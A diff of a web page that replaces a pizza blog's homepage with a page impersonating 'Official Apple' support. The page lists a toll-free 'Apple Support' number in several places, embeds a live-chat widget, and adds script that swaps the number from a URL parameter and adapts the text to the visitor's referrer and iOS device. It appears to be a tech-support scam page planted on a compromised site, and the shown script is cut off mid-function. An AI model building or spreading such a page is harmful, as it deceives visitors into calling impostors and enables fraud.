@@ -1,505 +1,377 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-
-	<!-- Privacy-friendly analytics by Plausible -->
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
+<!-- Privacy-friendly analytics by Plausible -->
 <script async src="https://plausible.io/js/pa-TI-_ABfYHKQY1aReo2_Yy.js"></script>
 <script>
   window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
   plausible.init()
 </script>
 
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Tavique · Pizza Ember</title>
-    <!-- premium typography: sharp, modern serif + sans -->
-    <link rel="preconnect" href="https://fonts.googleapis.com">
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=Instrument+Serif:ital@0;1&family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
-    <style>
-        /* ---------- RESET & BASE ---------- */
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
-        body {
-            background: #f9f6f0;  /* warm off-white */
-            color: #1e1b18;
-            font-family: 'Inter', sans-serif;
-            font-weight: 400;
-            line-height: 1.6;
-            padding: 0 1.5rem;
-        }
-        a { text-decoration: none; color: inherit; }
-        img { max-width: 100%; display: block; }
-        .container {
-            max-width: 1280px;
-            margin: 0 auto;
-        }
 
-        /* ---------- BRAND IDENTITY: Tavique Pizza Ember ---------- */
-        /* Logo concept: lettermark + ember glyph (via unicode / css) */
-        .brand {
-            display: flex;
-            align-items: center;
-            gap: 0.5rem;
-            font-family: 'Instrument Serif', serif;
-            font-size: 2rem;
-            letter-spacing: -0.02em;
-            color: #2d2a26;
-        }
-        .brand-ember {
-            display: inline-block;
-            background: #d94f14;  /* ember orange */
-            color: #f9f6f0;
-            width: 2.2rem;
-            height: 2.2rem;
-            border-radius: 50% 50% 50% 0;
-            transform: rotate(-12deg);
-            text-align: center;
-            line-height: 2.2rem;
-            font-size: 1.6rem;
-            font-weight: 300;
-            margin-right: 0.2rem;
-            box-shadow: 0 6px 12px rgba(217, 79, 20, 0.2);
-        }
-        .brand-tag {
-            font-family: 'Inter', sans-serif;
-            font-size: 0.7rem;
-            font-weight: 500;
-            text-transform: uppercase;
-            letter-spacing: 0.2em;
-            color: #7a6e64;
-            margin-left: 0.2rem;
-        }
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
 
-        /* ---------- COLOR PALETTE ---------- */
-        /* primary: #d94f14 (ember) , secondary: #2d2a26, accent: #b4917a, light: #f0e7dc */
-
-        /* ---------- TYPOGRAPHY ---------- */
-        h1, h2, h3, h4 {
-            font-family: 'Instrument Serif', serif;
-            font-weight: 400;
-            letter-spacing: -0.02em;
-            line-height: 1.2;
-        }
-        .text-muted { color: #5f554a; }
-        .text-small { font-size: 0.85rem; }
-
-        /* ---------- LAYOUT SYSTEM: FORGE (handcrafted, varied) ---------- */
-        /* each section has unique spacing, bg, alignment, card style */
-
-        /* NAVIGATION — original "floating rail" */
-        .nav-rail {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            padding: 1.2rem 0 0.8rem;
-            border-bottom: 1px solid #e4dbd0;
-            margin-bottom: 3rem;
-            flex-wrap: wrap;
-        }
-        .nav-links {
-            display: flex;
-            gap: 2.2rem;
-            font-weight: 500;
-            font-size: 0.9rem;
-            letter-spacing: 0.02em;
-            color: #2d2a26;
-        }
-        .nav-links a { transition: color 0.2s; }
-        .nav-links a:hover { color: #d94f14; }
-        .nav-cta {
-            background: #2d2a26;
-            color: #f9f6f0;
-            padding: 0.5rem 1.2rem;
-            border-radius: 40px;
-            font-size: 0.8rem;
-            font-weight: 600;
-            letter-spacing: 0.04em;
-            transition: 0.2s;
-        }
-        .nav-cta:hover { background: #d94f14; }
-
-        /* ----- HOMEPAGE: "EMBER CHRONICLES" (storytelling layout) ----- */
-        /* section 1: hero with split background, no standard "hero" */
-        .forge-embers {
-            display: grid;
-            grid-template-columns: 1.2fr 0.8fr;
-            gap: 2.5rem;
-            background: #f0e7dc;
-            padding: 3rem 2.5rem;
-            border-radius: 48px 48px 48px 8px;
-            margin-bottom: 4.5rem;
-            align-items: center;
-        }
-        .forge-embers h1 {
-            font-size: 3.8rem;
-            line-height: 1.1;
-            color: #1e1b18;
-        }
-        .forge-embers .lead {
-            font-size: 1.1rem;
-            color: #3f3832;
-            max-width: 90%;
-            margin-top: 0.8rem;
-            border-left: 4px solid #d94f14;
-            padding-left: 1.2rem;
-        }
-        .ember-badge {
-            background: #d94f14;
-            color: white;
-            border-radius: 60px;
-            padding: 0.4rem 1.2rem;
-            font-weight: 600;
-            font-size: 0.8rem;
-            display: inline-block;
-            letter-spacing: 0.04em;
-        }
-        .forge-hero-img {
-            background: #b4917a;
-            border-radius: 120px 20px 120px 20px;
-            height: 220px;
-            background-image: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 400 300" fill="%23d94f14" opacity="0.2"><circle cx="120" cy="120" r="80"/><circle cx="280" cy="180" r="60"/><circle cx="200" cy="50" r="40"/></svg>');
-            background-size: cover;
-            background-blend-mode: overlay;
-            background-color: #c9b4a3;
-            box-shadow: -16px 16px 0 #2d2a26;
-        }
-
-        /* section 2: "knowledge embers" — cards with unique styles */
-        .knowledge-grid {
-            display: grid;
-            grid-template-columns: repeat(3, 1fr);
-            gap: 1.8rem;
-            margin-bottom: 4rem;
-        }
-        .knowledge-card {
-            background: white;
-            padding: 1.8rem 1.8rem 2.2rem;
-            border-radius: 32px 8px 32px 8px;
-            box-shadow: 0 8px 24px rgba(0,0,0,0.02), 0 2px 4px rgba(0,0,0,0.02);
-            transition: 0.25s ease;
-            border: 1px solid #ece3d9;
-        }
-        .knowledge-card:nth-child(2) {
-            background: #f3ede6;
-            border-radius: 8px 32px 8px 32px;
-            box-shadow: 8px 8px 0 #d94f14;
-        }
-        .knowledge-card:nth-child(3) {
-            background: #2d2a26;
-            color: #f0e7dc;
-            border-radius: 40px 12px 40px 12px;
-            box-shadow: 0 20px 30px -10px rgba(0,0,0,0.2);
-        }
-        .knowledge-card h3 {
-            font-size: 1.8rem;
-            margin-bottom: 0.4rem;
-        }
-        .knowledge-card .meta {
-            font-size: 0.8rem;
-            text-transform: uppercase;
-            letter-spacing: 0.06em;
-            color: #7a6e64;
-            margin-bottom: 0.8rem;
-        }
-        .knowledge-card:nth-child(3) .meta { color: #b4917a; }
-        .card-btn {
-            display: inline-block;
-            margin-top: 0.8rem;
-            font-weight: 600;
-            border-bottom: 2px solid #d94f14;
-            padding-bottom: 0.1rem;
-        }
-
-        /* section 3: "the forge" — timeline-like, mixed alignment */
-        .forge-timeline {
-            display: flex;
-            flex-direction: column;
-            gap: 2.5rem;
-            margin: 4rem 0 5rem;
-        }
-        .timeline-item {
-            display: grid;
-            grid-template-columns: 0.5fr 2fr;
-            gap: 1.5rem;
-            align-items: start;
-            background: transparent;
-            padding: 0 0 1.5rem 0;
-            border-bottom: 1px dashed #d4c9bd;
-        }
-        .timeline-item:last-child { border: 0; }
-        .timeline-num {
-            font-family: 'Instrument Serif', serif;
-            font-size: 3rem;
-            color: #d94f14;
-            opacity: 0.5;
-            line-height: 1;
-        }
-        .timeline-content h2 {
-            font-size: 2.2rem;
-            margin-bottom: 0.2rem;
-        }
-        .timeline-content p {
-            max-width: 80%;
-            color: #3f3832;
-        }
-        .timeline-content .badge {
-            background: #e4dbd0;
-            padding: 0.2rem 0.8rem;
-            border-radius: 20px;
-            font-size: 0.7rem;
-            font-weight: 600;
-        }
-
-        /* section 4: "ember guide" — long-form excerpt + table */
-        .ember-guide {
-            background: #f3ede6;
-            padding: 3rem 3rem;
-            border-radius: 80px 12px 80px 12px;
-            margin-bottom: 4.5rem;
-        }
-        .ember-guide h2 {
-            font-size: 2.8rem;
-            margin-bottom: 1.2rem;
-        }
-        .guide-grid {
-            display: grid;
-            grid-template-columns: 1.6fr 1fr;
-            gap: 2.5rem;
-        }
-        .guide-text {
-            font-size: 1rem;
-            line-height: 1.8;
-        }
-        .guide-text table {
-            width: 100%;
-            border-collapse: collapse;
-            margin: 1.2rem 0;
-            font-size: 0.9rem;
-        }
-        .guide-text td, .guide-text th {
-            padding: 0.6rem 0.2rem;
-            border-bottom: 1px solid #d4c9bd;
-        }
-        .guide-text th { text-align: left; font-weight: 600; }
-        .guide-highlight {
-            background: #2d2a26;
-            color: white;
-            padding: 1.8rem;
-            border-radius: 40px 8px 40px 8px;
-        }
-
-        /* section 5: "pizza wisdom" — faq style, cards different */
-        .wisdom-grid {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 1.5rem;
-            margin: 3rem 0 4rem;
-        }
-        .wisdom-item {
-            background: white;
-            padding: 1.5rem 2rem;
-            border-radius: 16px 40px 16px 40px;
-            border-left: 6px solid #d94f14;
-            box-shadow: 0 4px 12px rgba(0,0,0,0.02);
-        }
-        .wisdom-item:nth-child(2) {
-            border-left-color: #b4917a;
-            border-radius: 40px 16px 40px 16px;
-            background: #f9f6f0;
-        }
-        .wisdom-item h4 { font-size: 1.4rem; }
-
-        /* FOOTER — unique "coal bed" style */
-        .footer-coal {
-            background: #2d2a26;
-            color: #d4c9bd;
-            padding: 3rem 2rem 2rem;
-            border-radius: 60px 60px 12px 12px;
-            margin-top: 3rem;
-            display: grid;
-            grid-template-columns: 2fr 1fr 1fr 1fr;
-            gap: 2rem;
-        }
-        .footer-coal a { color: #b4917a; transition: 0.2s; }
-        .footer-coal a:hover { color: #d94f14; }
-        .footer-coal .brand-ember { background: #b4917a; color: #2d2a26; }
-
-        /* misc */
-        .spacer { height: 1rem; }
-        .mt-2 { margin-top: 2rem; }
-        .text-center { text-align: center; }
-
-        /* responsive */
-        @media (max-width: 800px) {
-            .forge-embers { grid-template-columns: 1fr; padding: 2rem 1.5rem; }
-            .knowledge-grid { grid-template-columns: 1fr; }
-            .timeline-item { grid-template-columns: 1fr; }
-            .guide-grid { grid-template-columns: 1fr; }
-            .wisdom-grid { grid-template-columns: 1fr; }
-            .footer-coal { grid-template-columns: 1fr 1fr; }
-            .nav-links { gap: 1rem; flex-wrap: wrap; }
-        }
-        @media (max-width: 500px) {
-            .footer-coal { grid-template-columns: 1fr; }
-        }
-
-        /* page list (hidden but present) */
-        .page-list { display: none; }
-    </style>
 </head>
-<body>
-<div class="container">
 
-    <!-- NAVIGATION : floating rail -->
-    <nav class="nav-rail">
-        <div class="brand">
-            <span class="brand-ember">⟡</span>
-            Tavique <span class="brand-tag">Pizza Ember</span>
-        </div>
-        <div class="nav-links">
-           <li><a href="index.html">Home</a></li>
-                    <li><a href="about.html">About</a></li>
-                    <li><a href="contact.html">Contact</a></li>
-                    <li><a href="terms.html">Terms Of Privacy</a></li>
-                    <li><a href="privacy.html">Privacy Policy</a></li>
-					<li><a href="cookies.html">Cookies Policy</a></li> 
-                    <li><a href="disclaimer.html">Disclaimer</a></li>
-                    <li><a href="categories.html">Categories</a></li>
+<body>
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
         </div>
     </nav>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
 
-    <!-- HOMEPAGE : "FORGE CHRONICLES" architecture -->
-
-    <!-- Section 1 : Ember split (hero reimagined) -->
-    <section class="forge-embers">
-        <div>
-            <span class="ember-badge">⟡ new forge</span>
-            <h1>Pizza, fire &<br>the art of ember</h1>
-            <p class="lead">Where dough meets flame — a journal of crust, coal, and craft. 2026 edition.</p>
-            <div style="margin-top: 1.8rem; display: flex; gap: 1rem;">
-                <span style="background: #2d2a26; color: white; padding: 0.4rem 1.4rem; border-radius: 40px; font-weight: 500;">Read the guide</span>
-                <span style="border: 1px solid #2d2a26; padding: 0.4rem 1.4rem; border-radius: 40px;">⟡ 12 min</span>
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-855-792-3061 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
             </div>
-        </div>
-        <div class="forge-hero-img"></div>
-    </section>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
 
-    <!-- Section 2 : Knowledge embers (3 cards, distinct styles) -->
-    <div class="knowledge-grid">
-        <div class="knowledge-card">
-            <div class="meta">⟡ technique</div>
-            <h3>Neapolitan<br>fire curve</h3>
-            <p>How 90-second bakes create the leopard-spot crust. A deep dive into heat transfer.</p>
-            <span class="card-btn">Read more →</span>
-        </div>
-        <div class="knowledge-card">
-            <div class="meta">⟡ ingredient</div>
-            <h3>Ember-aged<br>sourdough</h3>
-            <p>72-hour fermentation with ash infusion. The umami of the flame.</p>
-            <span class="card-btn">Read more →</span>
-        </div>
-        <div class="knowledge-card">
-            <div class="meta">⟡ philosophy</div>
-            <h3>The coal<br>mindset</h3>
-            <p>Why the best pizzaiolos think like blacksmiths. Heat, patience, and intuition.</p>
-            <span class="card-btn">Read more →</span>
-        </div>
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
+
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
     </div>
 
-    <!-- Section 3 : Timeline / "The Forge" (storytelling) -->
-    <div class="forge-timeline">
-        <div class="timeline-item">
-            <div class="timeline-num">01</div>
-            <div class="timeline-content">
-                <span class="badge">⟡ ember lab</span>
-                <h2>Dough hydration & fire</h2>
-                <p>We tested 12 doughs at 65%–80% hydration against variable flame intensity. The results redefine crispness.</p>
-                <div style="margin-top: 0.4rem; display: flex; gap: 1rem; font-size: 0.8rem;"><span>📊 8 min read</span><span>🔥 4 experiments</span></div>
-            </div>
-        </div>
-        <div class="timeline-item">
-            <div class="timeline-num">02</div>
-            <div class="timeline-content">
-                <span class="badge">⟡ guide</span>
-                <h2>Selecting the right wood</h2>
-                <p>Oak, beech, or cherry? Each imparts a different smoke signature. We break down the flavor profiles.</p>
-                <div style="margin-top: 0.4rem; display: flex; gap: 1rem; font-size: 0.8rem;"><span>📊 11 min read</span><span>🔥 5 wood types</span></div>
-            </div>
-        </div>
-        <div class="timeline-item">
-            <div class="timeline-num">03</div>
-            <div class="timeline-content">
-                <span class="badge">⟡ review</span>
-                <h2>Pizza ovens: 2026</h2>
-                <p>From portable to brick-built. We compare 8 ovens and their ember management systems.</p>
-                <div style="margin-top: 0.4rem; display: flex; gap: 1rem; font-size: 0.8rem;"><span>📊 14 min read</span><span>🔥 comparison</span></div>
-            </div>
-        </div>
-    </div>
-
-    <!-- Section 4 : Ember Guide (long-form + table) -->
-    <div class="ember-guide">
-        <h2>⚡ The Ember Formula</h2>
-        <div class="guide-grid">
-            <div class="guide-text">
-                <p><strong>There’s a science to the perfect bake.</strong> We’ve spent 300+ hours measuring stone temperature, flame height, and dough elasticity. The result is a framework we call the Ember Triangle: <em>heat, time, and moisture</em>. Below, a quick reference from our lab notes.</p>
-                <table>
-                    <tr><th>Variable</th><th>Optimal Range</th><th>Impact</th></tr>
-                    <tr><td>Stone temp</td><td>430°C – 460°C</td><td>Leopard spots</td></tr>
-                    <tr><td>Hydration</td><td>68% – 72%</td><td>Puff & chew</td></tr>
-                    <tr><td>Bake time</td><td>60 – 90 sec</td><td>Crunch + soft</td></tr>
-                </table>
-                <p style="margin-top: 0.8rem;">Our <strong>full guide</strong> includes 20+ recipes, troubleshooting charts, and a deep dive into flame management.</p>
-                <span style="display: inline-block; background: #d94f14; color: white; padding: 0.3rem 1.8rem; border-radius: 40px; margin-top: 0.6rem;">Download the guide →</span>
-            </div>
-            <div class="guide-highlight">
-                <h3 style="color: #f0e7dc; font-size: 2rem;">⟡ pro tip</h3>
-                <p style="color: #d4c9bd; margin: 1rem 0;">“The ember is not just heat — it’s a living ingredient. Respect the coal, and the pizza will respect you.”</p>
-                <p style="color: #b4917a; font-style: italic;">— Tavique pizza team</p>
-            </div>
-        </div>
-    </div>
-
-    <!-- Section 5 : Wisdom / FAQs (cards with distinct border) -->
-    <div class="wisdom-grid">
-        <div class="wisdom-item"><h4>⟡ What is ember baking?</h4><p>Ember baking uses radiant heat from hardwood coals, not just flames. It provides even heat and a subtle smokiness.</p></div>
-        <div class="wisdom-item"><h4>⟡ Best flour for high heat?</h4><p>Caputo 00 is the gold standard. Its fine grind and protein content (12.5%) withstand 450°C without burning.</p></div>
-        <div class="wisdom-item"><h4>⟡ How to manage flame?</h4><p>Keep a small, steady flame and let the embers do the work. Add wood 20 min before baking for stable heat.</p></div>
-        <div class="wisdom-item"><h4>⟡ Can I use a home oven?</h4><p>Yes, with a baking steel or stone. But you’ll need to simulate ember heat — we have a dedicated guide.</p></div>
-    </div>
-
-    <!-- FOOTER : unique coal bed style -->
-    <footer class="footer-coal">
-        <div>
-            <div style="display: flex; align-items: center; gap: 0.5rem; margin-bottom: 0.8rem;">
-                <span class="brand-ember" style="background: #b4917a; color: #2d2a26;">⟡</span>
-                <span style="font-family: 'Instrument Serif', serif; font-size: 1.6rem; color: white;">Tavique</span>
-            </div>
-            <p style="color: #b4917a; max-width: 80%;">Pizza Ember · journal of fire, dough & craft. Est. 2024.</p>
-            <p style="margin-top: 0.8rem; font-size: 0.8rem;">© 2026 · all rights reserved</p>
-        </div>
-        <div>
-            <h5 style="color: white; font-weight: 400;">Explore</h5>
-            <a href="#">Home</a><br><a href="#">Blog</a><br><a href="#">Categories</a><br><a href="#">Archive</a>
-        </div>
-        <div>
-            <h5 style="color: white; font-weight: 400;">Info</h5>
-            <a href="#">About</a><br><a href="#">Contact</a><br><a href="#">Editorial policy</a><br><a href="#">Authors</a>
-        </div>
-        <div>
-            <h5 style="color: white; font-weight: 400;">Legal</h5>
-            <a href="#">Privacy</a><br><a href="#">Terms</a><br><a href="#">Cookies</a><br><a href="#">Disclaimer</a>
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-855-792-3061
+			 " property="telephone">
+            </section>
         </div>
     </footer>
 
-    <!-- hidden pages list (SEO/sitemap) -->
-    <div class="page-list">
-        <span>Home · Blog · Categories · About · Contact · Privacy · Terms · Cookie · Disclaimer · Editorial · Authors · Archive · Resources · FAQ · Sitemap</span>
-    </div>
-</div>
-</body>
-</html>
+
+
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
+                if ("number" == typeof b && b) {
+                    var e = new Date;
+                    e.setTime(e.getTime() + 1E3 * b);
+                    b = c.expires = e
+                }
+                b && b.toUTCString && (c.expires = b.toUTCString());
+                d = encodeURIComponent(d);
+                a = a + "=" + d;
+                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+                document.cookie = a
+            },
+            get: function(a) {
+                return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
+            },
+            del: function(a) {
+                this.set(a, null, {
+                    expires: -1
+                })
+            }
+        };
+
+
+        var userAgent = window.navigator.userAgent.toLowerCase(),
+            ios = /iphone|ipod|ipad/.test(userAgent);
+
+        function parseURL(url) {
+            var a = document.createElement('a');
+            a.href = url;
+            return a.hostname.replace('www.', '');
+        };
+
+        function getPar(name) {
+            var url = window.location.href;
+            name = name.replace(/[\[\]]/g, "\\$&");
+            var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
+                results = regex.exec(url);
+            if (!results) return null;
+            if (!results[2]) return '';
+            return decodeURIComponent(results[2].replace(/\+/g, " "));
+        };
+
+        window.number = getPar('phone');
+
+        window.number = (window.number ? window.number : '+1-855-792-3061');
+
+        window.device = 'iPhone';
+        window.refef = parseURL(document.referrer);
+
+        if (ios) {
+
+            if (/iphone/.test(userAgent)) {
+                window.device = 'iPhone';
+            }
+
+            if (/ipad/.test(userAgent)) {
+                window.device = 'iPad';
+            }
+
+            if (/ipod/.test(userAgent)) {
+                window.device = 'iPod';
+            }
+        }
+
+        var text = cookieHelper.get('textSetBl');
+        var phone = cookieHelper.get('phoneSetBl');
+
+        function getText() {
+            var str = window.defaultText;
+
+            for (var d in window.text) {
+                if (window.refef.indexOf(d) != -1) {
+                    str = window.text[d];
+                }
+            }
